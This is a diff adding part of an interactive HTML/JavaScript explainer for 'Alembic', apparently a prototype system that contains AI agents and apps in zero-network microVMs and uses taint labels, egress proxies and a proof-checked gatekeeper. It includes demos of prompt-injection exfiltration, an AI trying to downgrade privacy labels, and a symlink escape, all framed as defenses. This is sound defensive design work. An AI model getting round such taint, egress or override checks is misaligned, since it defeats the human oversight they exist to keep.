+            <h2 class="text-lg font-bold">Zero-NIC MicroVMs, 0-Cap Non-Root Guest &amp; Kernel Modules</h2>
+            <p class="text-sm text-[var(--muted-foreground)] mode-plain">Each app runs inside a <button class="jargon-term" onclick="openJargon('kvm')">KVM</button> <button class="jargon-term" onclick="openJargon('microvm')">microVM</button> with <strong>zero network cards</strong> and a tiny <button class="jargon-term" onclick="openJargon('guest-shim')">guest shim</button> as <button class="jargon-term" onclick="openJargon('pid1')">PID 1</button>. UID squashing lets untrusted code run as <code>65534:65534</code> with <strong>all 41 <button class="jargon-term" onclick="openJargon('linux-caps')">capabilities</button> dropped</strong>.</p>
+            <p class="text-sm text-[var(--muted-foreground)] mode-tech"><code>crates/vmm</code> spawns <button class="jargon-term" onclick="openJargon('virtiofs')">virtiofsd</button> (<code>--sandbox=namespace --translate-uid=squash-host:0:65534:65536</code>) + <code>cloud-hypervisor --seccomp true</code> under <button class="jargon-term" onclick="openJargon('cgroup')">cgroup v2</button> <code>/sys/fs/cgroup/boxes/</code>; kernel modules resolved declaratively via <code>pkgs.makeModulesClosure</code>.</p>
+            <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-2.5" id="vm-walls-grid"></div>
+            <div id="vm-wall-detail" class="p-4 rounded bg-[var(--content)] border border-[var(--border)] text-sm space-y-2"></div>
+            <details class="tricky-callout">
+              <summary><span>Edge cases: cgroup v2 <code>EBUSY</code>, UID squashing, and FD leaks</span><span class="callout-chevron">&#9654;</span></summary>
+              <div class="callout-body space-y-2">
+                <p><strong>1. cgroup v2 "No Internal Processes":</strong> Move PID 1 into <code>/sys/fs/cgroup/init.scope</code> first before enabling <code>+cpu +memory +pids</code> on <code>/sys/fs/cgroup/boxes/</code>.</p>
+                <p><strong>2. UID squashing for 41/41 caps dropped:</strong> Without <code>virtiofsd</code> UID translation, dropping <code>CAP_DAC_OVERRIDE</code>/<code>CAP_FOWNER</code> caused <code>EACCES</code> on branch writes.</p>
+                <p><strong>3. Inherited <code>AF_VSOCK</code> fds:</strong> Fixed with <button class="jargon-term" onclick="openJargon('cloexec')">SOCK_CLOEXEC</button>, <code>accept4</code>, and <code>F_DUPFD_CLOEXEC</code>.</p>
+              </div>
+            </details>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 6: COW STATE VOLUMES ==================== -->
+        <section id="page-6" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <h2 class="text-lg font-bold">CoW State Volumes: Branch, Diff, CAS Commit, Taint &amp; Rewind</h2>
+            <p class="text-sm text-[var(--muted-foreground)] mode-plain">Persistent data lives in named <strong>State Volumes</strong> backed by <button class="jargon-term" onclick="openJargon('cow')">copy-on-write</button> snapshots on <button class="jargon-term" onclick="openJargon('btrfs')">Btrfs</button>. <strong>Branchable</strong> volumes support parallel branches with atomic <button class="jargon-term" onclick="openJargon('cas')">CAS</button>; <strong>Exclusive</strong> volumes hold a single writer lease for databases.</p>
+            <p class="text-sm text-[var(--muted-foreground)] mode-tech"><code>crates/state-btrfs</code> runs <code>mkfs.btrfs -O squota</code> (<button class="jargon-term" onclick="openJargon('squota')">simple quotas</button>), <code>btrfs subvolume delete -c</code>, <code>qgroup destroy</code>, live <code>attached_pid</code> lock with dead-PID recovery, <button class="jargon-term" onclick="openJargon('onofollow')">O_NOFOLLOW</button> reads, and 40-hop chained-symlink rejection.</p>
+            <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-3">
+              <div class="flex flex-wrap items-center justify-between gap-2">
+                <span class="text-xs font-semibold uppercase tracking-wide text-[var(--muted-foreground)]">Interactive CoW Branch, CAS Conflict &amp; Tainted Rewind Simulator</span>
+                <button onclick="cowReset()" class="text-xs px-2.5 py-1 rounded border border-[var(--border)] hover:border-[var(--primary)]">Reset Volume</button>
+              </div>
+              <div class="flex flex-wrap gap-2 text-xs">
+                <button onclick="cowAction('branch1')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">1. Branch ws-1 (AI Untrusted)</button>
+                <button onclick="cowAction('branch2')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">2. Branch ws-2</button>
+                <button onclick="cowAction('commit1')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">3. CAS Commit ws-1</button>
+                <button onclick="cowAction('commit2')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">4. Commit ws-2 (conflict)</button>
+                <button onclick="cowAction('symlink')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--error)]">5. Chained Symlink Escape</button>
+                <button onclick="cowAction('crash')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--warning)]">6. Power Cut Cleanup</button>
+                <button onclick="cowAction('rewind')" class="px-3 py-1.5 rounded-md border border-[var(--border)] bg-[var(--card)] hover:border-[var(--warning)]">7. Rewind to Tainted Snap</button>
+              </div>
+              <div id="cow-state" class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs pt-1"></div>
+              <div id="cow-log" class="p-3 rounded bg-[var(--card)] border border-[var(--border)] text-xs font-mono text-[var(--muted-foreground)]"></div>
+            </div>
+            <details class="tricky-callout">
+              <summary><span>Edge cases: chained symlinks, 0-byte <code>ENOSPC</code> locks, and dual-file state</span><span class="callout-chevron">&#9654;</span></summary>
+              <div class="callout-body space-y-2">
+                <p><strong>1. Chained relative symlink escape:</strong> Both <code>state-btrfs</code> and <code>oci-fetcher</code> expand symlink chains iteratively (up to 40 hops) and reject loops or escapes.</p>
+                <p><strong>2. 0-byte lockfile deadlock:</strong> All three lock stores unlink <code>.lock</code> on write failure and expire 0-byte locks older than 2 seconds.</p>
+                <p><strong>3. Policy-first crash ordering:</strong> Until <code>catalog.json</code> and <code>host_policy.json</code> merge into one atomic store, <code>control-api</code> writes <code>Untrusted</code> to <code>HostPolicy</code> before advancing <code>HEAD</code>.</p>
+              </div>
+            </details>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 7: SECRETS, PROXIES & OCI ==================== -->
+        <section id="page-7" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <h2 class="text-lg font-bold">Secrets, Egress, Ingress &amp; OCI Fetcher Defenses</h2>
+            <p class="text-sm text-[var(--muted-foreground)] mode-plain">Three narrow host gatekeepers mediate every secret, outbound web call, and inbound request&mdash;plus an isolated Fetcher Box for upstream <button class="jargon-term" onclick="openJargon('oci')">OCI</button> images.</p>
+            <p class="text-sm text-[var(--muted-foreground)] mode-tech"><code>secret-broker</code> (<button class="jargon-term" onclick="openJargon('aead')">ChaCha20-Poly1305</button>, <code>/dev/shm</code>, <button class="jargon-term" onclick="openJargon('raii')">RAII</button> zero-wipe), <code>egress-proxy</code> (<button class="jargon-term" onclick="openJargon('ssrf')">SSRF</button>/<button class="jargon-term" onclick="openJargon('dns-rebinding')">rebinding</button>/<button class="jargon-term" onclick="openJargon('cl0')">CL.0</button>), <code>ingress-proxy</code>, and <code>oci-fetcher</code>.</p>
+            <div class="flex flex-wrap gap-2 text-xs" id="attack-buttons"></div>
+            <div id="attack-result" class="p-4 rounded bg-[var(--content)] border border-[var(--border)] text-sm space-y-1.5"></div>
+            <details class="tricky-callout">
+              <summary><span>Edge cases: CL.0 request smuggling and OCI whiteout limits</span><span class="callout-chevron">&#9654;</span></summary>
+              <div class="callout-body space-y-2">
+                <p><strong>1. CL.0 smuggling:</strong> Both proxies protect <code>content-length</code>, <code>transfer-encoding</code>, and <code>host</code> from <code>Connection:</code> hop-by-hop stripping.</p>
+                <p><strong>2. OCI whiteout DoS:</strong> <code>fetch_oci_image</code> wipes <code>rootfs/</code> first and counts <button class="jargon-term" onclick="openJargon('whiteout')"><code>.wh.*</code> whiteouts</button> toward <code>max_files</code>.</p>
+              </div>
+            </details>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 8: RUST PID 1 & SIGNED A/B ==================== -->
+        <section id="page-8" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <h2 class="text-lg font-bold">Pure-Rust PID 1 Appliance &amp; 5-Boot Signed A/B Rollback</h2>
+            <p class="text-sm text-[var(--muted-foreground)] mode-plain">Zero <button class="jargon-term" onclick="openJargon('systemd')">systemd</button>, zero shell <code>/init</code>. Every OS slot is <button class="jargon-term" onclick="openJargon('ed25519')">Ed25519</button>-signed against an immutable key in <button class="jargon-term" onclick="openJargon('initramfs')">initramfs</button> plus a pinned minimum security version.</p>
+            <p class="text-sm text-[var(--muted-foreground)] mode-tech"><code>crates/appliance-init</code> mounts <code>/dev/vda</code> (<code>mkfs.btrfs -O squota</code> on blank disks), sweeps crashed branches before slot selection, enforces <code>/etc/alembic/ab-verifying-key.hex</code> + <code>ab-min-security-version</code>, serves <code>control.sock</code> + <code>planner.sock</code>, and execs the verified slot binary even in <code>Headless</code> mode.</p>
+            <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-3">
+              <div class="flex flex-wrap items-center justify-between gap-2">
+                <span class="text-xs font-semibold uppercase tracking-wide text-[var(--muted-foreground)]">Interactive 5-Boot Signed A/B Walkthrough (<code>appliance-qemu-test</code>)</span>
+                <div class="flex gap-1.5 text-xs">
+                  <button onclick="abStep(-1)" class="px-2.5 py-1 rounded border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">&larr; Prev Boot</button>
+                  <button onclick="abStep(1)" class="px-2.5 py-1 rounded border border-[var(--border)] bg-[var(--card)] hover:border-[var(--primary)]">Next Boot &rarr;</button>
+                </div>
+              </div>
+              <div id="ab-stepper" class="flex flex-wrap gap-1.5 text-xs"></div>
+              <div id="ab-view" class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs"></div>
+              <div id="ab-explain" class="p-3 rounded bg-[var(--card)] border border-[var(--border)] text-sm"></div>
+            </div>
+            <details class="tricky-callout">
+              <summary><span>Edge cases: first-boot power cut vs. missing <code>boot_state.json</code></span><span class="callout-chevron">&#9654;</span></summary>
+              <div class="callout-body space-y-2">
+                <p>When <code>boot_state.json</code> is missing, Alembic fails closed if <code>slots/b/gen</code> exists or if <code>slots/a/gen</code> mismatches <code>seed-gen.json</code>; real hardware still needs offline release keys + <button class="jargon-term" onclick="openJargon('tpm')">TPM</button>/UEFI Secure Boot.</p>
+              </div>
+            </details>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 9: WORKSTATION CLI & OCI FETCHER ==================== -->
+        <section id="page-9" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <h2 class="text-lg font-bold">Workstation UX (<code>alembicctl</code>) &amp; Upstream OCI Fetcher Box</h2>
+              <span class="text-xs px-2 py-0.5 rounded bg-[var(--content)] border border-[var(--border)] text-[var(--warning)]">Prototype</span>
+            </div>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-4 text-sm">
+              <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-2">
+                <div class="font-semibold text-[var(--primary)]"><code>crates/alembicctl</code> &mdash; GUI-Wrappable CLI</div>
+                <p class="text-xs text-[var(--muted-foreground)]">Wraps the Control API with <code>--json</code> output so a future desktop UI can render diffs, privacy labels, and Keep/Undo sheets.</p>
+                <pre class="p-2.5 rounded bg-[var(--card)] border border-[var(--border)] text-xs overflow-x-auto">alembicctl status [--json]
+alembicctl volumes init notes --mode branchable
+alembicctl label notes --sensitivity sensitive --integrity trusted
+alembicctl run --volume notes -- cmd...  # diff -&gt; [Keep/Discard]
+alembicctl discard &lt;branch-id&gt;
+alembicctl rewind notes &lt;snapshot-id&gt;    # preserves taint
+alembicctl update stage|confirm ...
+alembicctl override trust-key|sign ...</pre>
+              </div>
+              <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-2">
+                <div class="font-semibold text-[var(--primary)]"><code>crates/oci-fetcher</code> &mdash; Zero Self-Hosted <code>nixpkgs</code></div>
+                <p class="text-xs text-[var(--muted-foreground)] mode-plain">A throwaway Fetcher Box pulls upstream <button class="jargon-term" onclick="openJargon('oci')">OCI</button> images through an allowlisted proxy, checks SHA-256 digests, unpacks them into a frozen read-only snapshot, and boots a zero-NIC microVM.</p>
+                <p class="text-xs text-[var(--muted-foreground)] mode-tech">Verified live by <code>oci-verify</code>: enforces <code>Public + Untrusted</code> cache volumes, pulls via <code>AF_VSOCK</code> &rarr; <code>egress-proxy</code>, runs sealed RO snapshot as 0-cap <code>uid=65534</code>. Deferred: swap plaintext HTTP/tar for <code>hyper</code>+<code>rustls</code>+<code>tar</code>+<code>flate2</code>.</p>
+              </div>
+            </div>
+            <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-3">
+              <div class="text-xs font-semibold uppercase tracking-wide text-[var(--muted-foreground)]">Split-Task Pipeline (Everyday AI Without Override Fatigue)</div>
+              <div class="flex flex-wrap gap-2 text-xs" id="ux-steps"></div>
+              <div id="ux-detail" class="p-3.5 rounded bg-[var(--card)] border border-[var(--border)] text-sm space-y-1.5"></div>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 10: TRADE-OFFS & STATUS ==================== -->
+        <section id="page-10" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div>
+              <h2 class="text-lg font-bold">Design Trade-offs &amp; Open Risks</h2>
+              <p class="text-xs text-[var(--muted-foreground)] mt-0.5">Six core assumptions in the architecture and the concrete failure modes or open engineering work associated with each.</p>
+            </div>
+            <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-2.5" id="assumptions-grid"></div>
+            <div id="assumption-detail" class="p-4 rounded bg-[var(--content)] border border-[var(--border)] text-sm space-y-3"></div>
+          </div>
+
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <h2 class="text-lg font-bold">Component Status</h2>
+                <p class="text-xs text-[var(--muted-foreground)] mt-0.5">What is implemented in the current headless prototype, what is early prototype code, and what is not built yet.</p>
+              </div>
+              <div class="flex flex-wrap gap-1.5 text-xs" id="status-filters"></div>
+            </div>
+            <div class="overflow-x-auto">
+              <table class="w-full text-xs text-left border-collapse">
+                <thead>
+                  <tr class="border-b border-[var(--border)] text-[var(--muted-foreground)] font-mono text-[11px] uppercase tracking-wider">
+                    <th class="py-2 pr-3">Component</th>
+                    <th class="py-2 px-3">Layer</th>
+                    <th class="py-2 px-3">Status</th>
+                    <th class="py-2 pl-3">Notes</th>
+                  </tr>
+                </thead>
+                <tbody id="status-table-body"></tbody>
+              </table>
+            </div>
+          </div>
+        </section>
+
+        <!-- ==================== PAGE 11: JARGON DECODER ==================== -->
+        <section id="page-11" class="page-panel space-y-4">
+          <div class="bg-[var(--card)] border border-[var(--border)] rounded-md p-4 space-y-3">
+            <div class="flex flex-wrap items-center justify-between gap-2">
+              <div>
+                <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Reference</div>
+                <h2 class="text-lg font-bold">Glossary (42 terms)</h2>
+                <p class="text-xs text-[var(--muted-foreground)]">Short summary, technical meaning, Alembic usage, and section link for each term.</p>
+              </div>
+              <span id="glossary-count" class="text-xs px-2.5 py-1 rounded-sm bg-[var(--content)] border border-[var(--border)] text-[var(--primary)] font-semibold">42 terms</span>
+            </div>
+            <div class="flex flex-col sm:flex-row gap-3">
+              <input id="glossary-search" type="search" oninput="renderGlossary()" placeholder="Search terms like alembic, vsock, CAS, taint, cgroup, Lean, CL.0, squota..." class="flex-1 px-3 py-2 rounded bg-[var(--content)] border border-[var(--border)] text-sm text-[var(--foreground)] placeholder:text-[var(--muted-foreground)] focus:outline-none focus:border-[var(--primary)]" />
+              <div class="flex flex-wrap gap-1.5 text-xs" id="glossary-cats"></div>
+            </div>
+            <div id="glossary-grid" class="grid grid-cols-1 md:grid-cols-2 gap-3"></div>
+          </div>
+        </section>
+
+        <!-- Bottom Prev / Next -->
+        <footer class="flex items-center justify-between border-t border-[var(--border)] pt-3 mt-2 text-xs">
+          <button id="prev-page" onclick="goPage(currentPage - 1)" class="px-3 py-1.5 rounded-md border border-[var(--border)] hover:border-[var(--primary)] disabled:opacity-40">&larr; Previous</button>
+          <span id="page-indicator" class="text-[var(--muted-foreground)] font-medium"></span>
+          <button id="next-page" onclick="goPage(currentPage + 1)" class="px-3 py-1.5 rounded-md border border-[var(--border)] hover:border-[var(--primary)] disabled:opacity-40">Next &rarr;</button>
+        </footer>
+      </main>
+    </div>
+  </div>
+
+  <!-- Slide-Over Jargon Drawer -->
+  <div id="jargon-backdrop" onclick="closeJargon()" class="fixed inset-0 bg-black/60 z-40"></div>
+  <aside id="jargon-drawer" role="dialog" aria-modal="true" aria-label="Jargon Explainer" class="fixed top-0 right-0 h-full w-full max-w-md bg-[var(--card)] border-l border-[var(--border)] z-50 flex flex-col shadow-2xl">
+    <div class="p-4 border-b border-[var(--border)] flex items-start justify-between gap-3">
+      <div class="space-y-1 min-w-0">
+        <span id="jd-cat" class="px-2 py-0.5 rounded-sm text-xs font-semibold bg-[var(--content)] border border-[var(--border)] text-[var(--primary)]"></span>
+        <h3 id="jd-term" class="text-lg font-bold tracking-tight"></h3>
+      </div>
+      <button onclick="closeJargon()" class="px-2.5 py-1 rounded-md border border-[var(--border)] bg-[var(--content)] text-xs hover:border-[var(--primary)]" aria-label="Close">Esc &times;</button>
+    </div>
+    <div class="p-5 overflow-y-auto flex-1 space-y-4 text-sm">
+      <div class="p-3.5 rounded bg-[var(--content)] border border-[var(--border)] space-y-1">
+        <div class="text-xs font-semibold uppercase tracking-wide text-[var(--primary)]">Summary</div>
+        <p id="jd-analogy" class="text-[var(--foreground)] font-medium"></p>
+      </div>
+      <div class="space-y-1">
+        <div class="text-xs font-semibold uppercase tracking-wide text-[var(--muted-foreground)]">Definition</div>
+        <p id="jd-plain" class="text-[var(--muted-foreground)] leading-relaxed"></p>
+      </div>
+      <div class="p-3.5 rounded bg-[var(--content)] border border-[var(--border)] space-y-1">
+        <div class="text-xs font-semibold uppercase tracking-wide text-[var(--success)]">In Alembic</div>
+        <p id="jd-tech" class="text-[var(--muted-foreground)] text-xs leading-relaxed font-mono"></p>
+      </div>
+    </div>
+    <div class="p-4 border-t border-[var(--border)] flex items-center justify-between gap-2 text-xs">
+      <button id="jd-jump" class="px-3 py-1.5 rounded-md bg-[var(--primary)] text-[var(--primary-foreground)] font-semibold">See in Context &rarr;</button>
+      <button onclick="closeJargon(); goPage(11);" class="px-3 py-1.5 rounded-md border border-[var(--border)] hover:border-[var(--primary)]">Open Glossary</button>
+    </div>
+  </aside>
+
+  <script>
+    // Theme toggle (public GitHub Pages default: dark)
+    function applyTheme(t) {
+      document.documentElement.setAttribute('data-theme', t);
+      const btn = document.getElementById('theme-toggle');
+      if (btn) btn.textContent = t === 'dark' ? 'Light' : 'Dark';
+      try { localStorage.setItem('alembic-theme', t); } catch (_) {}
+    }
+    function toggleTheme() {
+      const cur = document.documentElement.getAttribute('data-theme') || 'dark';
+      applyTheme(cur === 'dark' ? 'light' : 'dark');
+    }
+    try {
+      const saved = localStorage.getItem('alembic-theme');
+      if (saved === 'light' || saved === 'dark') applyTheme(saved);
+    } catch (_) {}
+
+    const NAV_GROUPS = [
+      { label: 'Overview', pages: [0, 1, 2] },
+      { label: 'Architecture', pages: [3, 4, 5, 6, 7, 8, 9] },
+      { label: 'Status & Reference', pages: [10, 11] }
+    ];
+    const PAGES = [
+      { id: 0, short: 'Overview', title: 'Overview' },
+      { id: 1, short: 'Comparisons', title: 'Comparisons' },
+      { id: 2, short: 'Walkthrough', title: 'Model Walkthrough' },
+      { id: 3, short: 'System Map', title: 'System Map' },
+      { id: 4, short: 'Gatekeeper', title: 'Gatekeeper & Proofs' },
+      { id: 5, short: 'MicroVMs', title: 'MicroVM Isolation' },
+      { id: 6, short: 'CoW State', title: 'CoW State Volumes' },
+      { id: 7, short: 'Proxies', title: 'Secrets & Proxies' },
+      { id: 8, short: 'A/B Boot', title: 'PID 1 & A/B Boot' },
+      { id: 9, short: 'CLI & OCI', title: 'CLI & OCI Fetcher' },
+      { id: 10, short: 'Trade-offs', title: 'Trade-offs & Status' },
+      { id: 11, short: 'Glossary (42)', title: 'Glossary (42)' }
+    ];
+
+    let currentPage = 0, currentDepth = 'plain', selectedMapNode = 'gatekeeper', selectedPrimitive = 0;
+    let selectedGk = 0, selectedWall = 0, selectedAttack = 0, currentAb = 0, selectedUxStep = 0;
+    let selectedAssumption = 0, selectedPromptCmp = 0, currentGapFilter = 'all', currentGlossaryCat = 'all';
+
+    function setDepth(mode) {
+      currentDepth = mode;
+      const isTech = mode === 'tech';
+      document.body.classList.toggle('show-tech', isTech);
+      document.getElementById('btn-plain').className = 'px-2.5 py-1 rounded-md transition-colors ' + (!isTech ? 'bg-[var(--primary)] text-[var(--primary-foreground)]' : 'text-[var(--muted-foreground)] hover:text-[var(--foreground)]');
+      document.getElementById('btn-tech').className = 'px-2.5 py-1 rounded-md transition-colors ' + (isTech ? 'bg-[var(--primary)] text-[var(--primary-foreground)]' : 'text-[var(--muted-foreground)] hover:text-[var(--foreground)]');
+      renderProofExplorer();
+      renderPhotoDemo();
+    }
+
+    function renderNav() {
+      document.getElementById('desktop-nav').innerHTML = NAV_GROUPS.map(g =>
+        `<div class="px-2 pt-2 pb-1 text-xs font-semibold uppercase tracking-wider text-[var(--muted-foreground)]">${g.label}</div>` +
+        g.pages.map(id => {
+          const p = PAGES[id];
+          return `<button onclick="goPage(${p.id})" class="nav-btn text-left px-2.5 py-1.5 text-xs font-medium transition-colors ${p.id === currentPage ? 'active' : 'text-[var(--muted-foreground)] hover:text-[var(--foreground)] hover:bg-[var(--content)]'}">${p.title}</button>`;
+        }).join('')
+      ).join('');
+      document.getElementById('mobile-nav').innerHTML = PAGES.map(p =>
+        `<button onclick="goPage(${p.id})" class="nav-btn shrink-0 px-2.5 py-1 rounded border border-[var(--border)] bg-[var(--card)] font-medium ${p.id === currentPage ? 'active' : 'text-[var(--muted-foreground)]'}">${p.short}</button>`
+      ).join('');
+      document.getElementById('page-indicator').textContent = `Page ${currentPage + 1} of ${PAGES.length} — ${PAGES[currentPage].short}`;
+      document.getElementById('prev-page').disabled = currentPage === 0;
+      document.getElementById('next-page').disabled = currentPage === PAGES.length - 1;
+    }
+
+    function goPage(idx) {
+      if (idx < 0 || idx >= PAGES.length) return;
+      currentPage = idx;
+      document.querySelectorAll('.page-panel').forEach((el, i) => el.classList.toggle('active', i === idx));
+      renderNav();
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    // ===== Track I Demos =====
+    let hijacked = false;
+    function toggleHijack() {
+      hijacked = !hijacked;
+      document.getElementById('hijack-story').classList.toggle('hidden', !hijacked);
+      const badge = document.getElementById('hijack-badge');
+      const btn = document.getElementById('btn-hijack');
+      const room = document.getElementById('shared-room');
+      if (hijacked) {
+        badge.textContent = 'Exfiltrated'; badge.style.color = 'var(--error)'; badge.style.borderColor = 'var(--error)';
+        room.style.borderColor = 'var(--error)'; btn.textContent = 'Reset simulation';
+        ['room-bank', 'room-photos', 'room-web', 'room-ai'].forEach(id => document.getElementById(id).style.borderColor = 'var(--error)');
+      } else {
+        badge.textContent = 'Shared UID'; badge.style.color = ''; badge.style.borderColor = '';
+        room.style.borderColor = ''; btn.textContent = 'Simulate prompt injection';
+        ['room-bank', 'room-photos', 'room-web', 'room-ai'].forEach(id => document.getElementById(id).style.borderColor = '');
+      }
+    }
+
+    function highlightCompare(key) {
+      ['normal', 'qubes', 'sandbox', 'camel', 'prompts'].forEach(k => {
+        const el = document.getElementById('cmp-' + k);
+        el.style.borderColor = k === key ? 'var(--primary)' : 'var(--border)';
+        el.style.boxShadow = 'none';
+        el.style.opacity = k === key ? '1' : '0.55';
+      });
+    }
+
+    const labelState = { photos: 'private', steam: 'public' };
+    function renderLabels() {
+      const pBtn = document.getElementById('toggle-photos'), pTag = document.getElementById('tag-photos');
+      pBtn.textContent = labelState.photos === 'private' ? 'Private (Default)' : 'Public (Changed by you)';
+      pBtn.className = 'text-xs font-semibold px-3 py-1 rounded-sm border ' + (labelState.photos === 'private' ? 'tint-error text-[var(--error)]' : 'tint-success text-[var(--success)]');
+      pTag.textContent = labelState.photos === 'private' ? 'Sensitive' : 'Public';
+      const sBtn = document.getElementById('toggle-steam'), sTag = document.getElementById('tag-steam');
+      sBtn.textContent = labelState.steam === 'public' ? 'Public' : 'Private (Changed by you)';
+      sBtn.className = 'text-xs font-semibold px-3 py-1 rounded-sm border ' + (labelState.steam === 'public' ? 'tint-success text-[var(--success)]' : 'tint-error text-[var(--error)]');
+      sTag.textContent = labelState.steam === 'public' ? 'Public' : 'Sensitive';
+    }
+    function toggleLabel(k) { labelState[k] = labelState[k] === 'private' ? 'public' : 'private'; renderLabels(); }
+    function tryAiDowngrade() { document.getElementById('ai-downgrade-result').classList.remove('hidden'); }
+
+    function setPlan(mode) {
+      const u = mode === 'unsafe';
+      document.getElementById('view-plan-unsafe').classList.toggle('hidden', !u);
+      document.getElementById('view-plan-safe').classList.toggle('hidden', u);
+      const uBtn = document.getElementById('plan-unsafe'), sBtn = document.getElementById('plan-safe');
+      uBtn.style.background = u ? 'var(--error)' : 'var(--content)'; uBtn.style.color = u ? 'var(--primary-foreground)' : 'var(--foreground)'; uBtn.style.borderColor = u ? 'var(--error)' : 'var(--border)';
+      sBtn.style.background = !u ? 'var(--success)' : 'var(--content)'; sBtn.style.color = !u ? 'var(--primary-foreground)' : 'var(--foreground)'; sBtn.style.borderColor = !u ? 'var(--success)' : 'var(--border)';
+    }
+
+    const EGRESS_MODES = ['none', 'restricted', 'unrestricted'];
+    const EGRESS_PLAIN = { none: 'None', restricted: 'Allowlist', unrestricted: 'Open Web' };
+    const ALL_STATES = [];
+    for (const u of [false, true]) for (const s of [false, true]) for (const e of EGRESS_MODES) for (const o of [false, true]) ALL_STATES.push({ untrusted: u, sensitive: s, egress: e, override: o });
+    let proofInput = { untrusted: true, sensitive: true, egress: 'unrestricted', override: false }, sweepTimer = null, verifiedCount = 0;
+    const admitSimple = st => !(st.untrusted && st.sensitive && st.egress === 'unrestricted' && !st.override);
+    function flipProofInput(field) {
+      proofInput[field] = field === 'egress' ? EGRESS_MODES[(EGRESS_MODES.indexOf(proofInput.egress) + 1) % 3] : !proofInput[field];
+      renderProofExplorer();
+    }
+    function selectState(i) { proofInput = { ...ALL_STATES[i] }; renderProofExplorer(); }
+    function renderProofExplorer() {
+      const isTech = currentDepth === 'tech';
+      const fmtB = b => isTech ? String(b) : (b ? 'Yes' : 'No');
+      document.getElementById('pi-untrusted').textContent = fmtB(proofInput.untrusted);
+      document.getElementById('pi-sensitive').textContent = fmtB(proofInput.sensitive);
+      document.getElementById('pi-egress').textContent = isTech ? proofInput.egress : EGRESS_PLAIN[proofInput.egress];
+      document.getElementById('pi-override').textContent = fmtB(proofInput.override);
+      const ok = admitSimple(proofInput), idx = ALL_STATES.findIndex(x => x.untrusted === proofInput.untrusted && x.sensitive === proofInput.sensitive && x.egress === proofInput.egress && x.override === proofInput.override);
+      const v = document.getElementById('proof-verdict');
+      v.className = 'rounded border p-3 text-xs ' + (ok ? 'tint-success' : 'tint-error');
+      v.innerHTML = ok ? `<strong class="text-[var(--success)]">ALLOWED (#${idx+1}/24)</strong> — ${proofInput.override && proofInput.untrusted && proofInput.sensitive && proofInput.egress === 'unrestricted' ? 'Allowed only because of explicit manual override.' : 'Missing at least one dangerous ingredient.'}`
+                       : `<strong class="text-[var(--error)]">BLOCKED (#${idx+1}/24)</strong> — Untrusted + Private + Open Web without override. Rejected before boot.`;
+      document.getElementById('truth-grid').innerHTML = ALL_STATES.map((st, i) => {
+        const a = admitSimple(st), sel = i === idx, chk = i < verifiedCount;
+        return `<button onclick="selectState(${i})" class="rounded py-1 px-0.5 text-center font-mono text-xs border" style="background:${a ? 'color-mix(in srgb,var(--success) 16%,var(--content))' : 'color-mix(in srgb,var(--error) 22%,var(--content))'};border-color:${sel || chk ? 'var(--primary)' : 'var(--border)'};border-width:${sel ? '2px' : '1px'};color:${a ? 'var(--success)' : 'var(--error)'}">${a ? 'OK' : 'NO'}<div style="color:var(--muted-foreground)">#${i+1}</div></button>`;
+      }).join('');
+    }
+    function runProofSweep() {
+      if (sweepTimer) clearInterval(sweepTimer);
+      verifiedCount = 0; const st = document.getElementById('sweep-status'); st.style.color = 'var(--primary)';
+      sweepTimer = setInterval(() => {
+        verifiedCount++; proofInput = { ...ALL_STATES[verifiedCount - 1] };
+        st.textContent = `Checking ${verifiedCount} / 24...`; renderProofExplorer();
+        if (verifiedCount >= 24) {
+          clearInterval(sweepTimer); sweepTimer = null;
+          proofInput = { untrusted: true, sensitive: true, egress: 'unrestricted', override: false };
+          st.textContent = '24 / 24 checked (0 loopholes)'; st.style.color = 'var(--success)'; renderProofExplorer();
+        }
+      }, 55);
+    }
+    const SYMBOLS = {
+      arrow: '<strong>&rarr; (if ... then)</strong>: If Gatekeeper admits <code>ws</code>, the forbidden combination below is guaranteed false.',
+      not: '<strong>&not; (not)</strong>: Impossible for all four conditions to happen simultaneously.',
+      and: '<strong>&and; (and)</strong>: Untrusted input AND sensitive data AND unrestricted egress AND no override.',
+      decide: '<strong>by cases ... &lt;;&gt; decide</strong>: Lean\'s proof kernel checks every combination mechanically. Even one loophole fails the build.'
+    };
